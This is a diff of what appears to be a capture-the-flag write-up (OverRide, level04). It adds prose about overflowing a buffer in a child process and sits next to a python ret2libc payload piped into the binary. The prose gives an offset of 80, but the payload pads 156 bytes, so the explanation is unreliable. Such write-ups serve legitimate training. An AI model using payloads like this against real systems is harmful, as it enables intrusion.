@@ -40,6 +40,10 @@ int __cdecl main(int argc, const char **argv, const char **envp)
 }
 ```
 
+Looking at the source code, it looks like we can overflow the buffer `s` and overwrite the return address. However this overflow happens on the child process
+
+In order to do so we need a few addresses to build our payload. First the offset of our buffer, which we can get by using a pattern-generator. With that we know the offset is 80. Next we need the address of system, exit and our /bin/sh.
+
 ```shell
 level04@OverRide:~$ python -c 'print "A"*156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"' > /tmp/payload
 level04@OverRide:~$ cat /tmp/payload - | ./level04
